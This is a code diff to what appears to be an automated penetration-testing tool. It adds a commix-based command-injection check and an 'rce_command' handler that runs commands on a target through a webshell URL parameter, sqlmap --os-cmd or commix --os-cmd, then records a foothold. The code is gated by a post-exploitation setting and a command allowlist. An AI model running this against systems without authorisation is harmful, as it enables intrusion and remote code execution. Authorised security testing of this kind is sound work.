@@ -32,6 +32,7 @@ def execute(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         "content_discovery": content_discovery,
         "vuln_scan": vuln_scan,
         "sqli_test": sqli_test,
+        "cmd_injection_test": cmd_injection_test,
         "exploit_check": exploit_check,
         "exploit_run": exploit_run,
         "credential_validation": credential_validation,
@@ -39,6 +40,7 @@ def execute(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         "kerberoast": kerberoast,
         "pass_the_hash": pass_the_hash,
         "dcsync": dcsync,
+        "rce_command": rce_command,
         "persistence": _persistence,
     }.get(intent.type)
     if handler is None:
@@ -213,6 +215,32 @@ def sqli_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         result.summary = f"no SQL injection confirmed on {url}"
         result.limitations.append("a bounded sqlmap run cannot prove absence of injection")
     result.artifacts = {"vulnerable": vulnerable, "parameter": parameter, "dbms": dbms}
+    return result
+
+
+def cmd_injection_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    url = intent.target
+    out = ctx.artifact_dir(intent)
+    argv = ["--url", url, "--batch", "--level=1", "--threads=1", "--output-dir", str(out / "commix")]
+    if intent.payload.get("data"):
+        argv += ["--data", intent.payload["data"]]
+    cmd = Command(label="cmd_injection_test", tool="commix", argv=argv,
+                  targets=[urlparse(url).hostname or url],
+                  timeout=ctx.app.config.offensive.timeouts.get("cmd_injection_test", 600))
+    result = ctx.run(cmd, out_dir=out)
+    if not result.succeeded:
+        return result
+    text = ctx.read_text(result.stdout_path, 2_000_000) + "\n" + ctx.read_text(result.stderr_path, 500_000)
+    vulnerable = bool(re.search(r"is vulnerable to|command injection|OS command injection", text, re.I))
+    if vulnerable:
+        value = {"type": "cmdi", "url": url, "severity": "high", "evidence": "commix reported command injection"}
+        result.assets.append(AssetCandidate("vulnerability", f"cmdi:{url}", value))
+        result.facts.append(IntentFact("cmdi.confirmed", value, "cmd_injection_test"))
+        result.summary = f"Command injection confirmed on {url}"
+    else:
+        result.summary = f"no command injection confirmed on {url}"
+        result.limitations.append("a bounded commix run cannot prove absence of command injection")
+    result.artifacts = {"vulnerable": vulnerable}
     return result
 
 
@@ -438,6 +466,48 @@ def dcsync(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     result.artifacts = {"accounts": len(hashes), "dump": dump.name}
     if not hashes:
         result.limitations.append("no hashes returned (the account may lack DCSync rights)")
+    return result
+
+
+def rce_command(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    if not ctx.app.config.offensive.allow_post_exploitation:
+        return ToolOutcome(status="failed", summary="post-exploitation is disabled by configuration",
+                           error="offensive.allow_post_exploitation is false", limitations=["no command ran"])
+    vector = intent.payload.get("vector")
+    command = intent.payload.get("command", "id")
+    if command not in SAFE_EXEC_COMMANDS:
+        raise IntentError(f"rce_command only permits {', '.join(SAFE_EXEC_COMMANDS)}")
+    url = intent.target
+    host = urlparse(url).hostname or url
+    out = ctx.artifact_dir(intent)
+    if vector == "webshell":
+        cmd = Command(label="rce_command", tool="curl",
+                      argv=["-sS", "-k", "--max-time", "20", f"{url}?cmd={command}"],
+                      targets=[host], timeout=ctx.app.config.offensive.timeouts.get("rce_command", 60))
+    elif vector == "sqlmap":
+        cmd = Command(label="rce_command", tool="sqlmap",
+                      argv=["-u", url, "--batch", "--os-cmd", command, "--output-dir", str(out / "sqlmap")],
+                      targets=[host], timeout=ctx.app.config.offensive.timeouts.get("rce_command", 600))
+    elif vector == "commix":
+        cmd = Command(label="rce_command", tool="commix",
+                      argv=["--url", url, "--batch", "--os-cmd", command, "--output-dir", str(out / "commix")],
+                      targets=[host], timeout=ctx.app.config.offensive.timeouts.get("rce_command", 600))
+    else:
+        raise IntentError(f"unsupported rce_command vector {vector!r}")
+    result = ctx.run(cmd, out_dir=out)
+    if not result.succeeded:
+        return result
+    text = ctx.read_text(result.stdout_path, 2_000_000) + "\n" + ctx.read_text(result.stderr_path, 500_000)
+    confirmed = bool(re.search(r"uid=\d+\(|nt authority|desktop-[a-z0-9]+|[A-Za-z0-9_.\-]+\\\\[A-Za-z0-9_]", text, re.I))
+    value = {"vector": vector, "url": url, "host": host, "command": command,
+             "confirmed": confirmed, "output": _clip(text, 4000)}
+    result.facts.append(IntentFact("rce.command", value, "rce_command"))
+    result.assets.append(AssetCandidate("foothold", f"foothold:{vector}:{host}", value, sensitive=True))
+    result.summary = f"RCE `{command}` via {vector} on {host}: " + ("foothold" if confirmed else "unconfirmed")
+    result.artifacts = {"vector": vector, "host": host, "command": command, "confirmed": confirmed}
+    result.sensitive = True
+    if not confirmed:
+        result.limitations.append("command output did not look like a shell response")
     return result
 
 
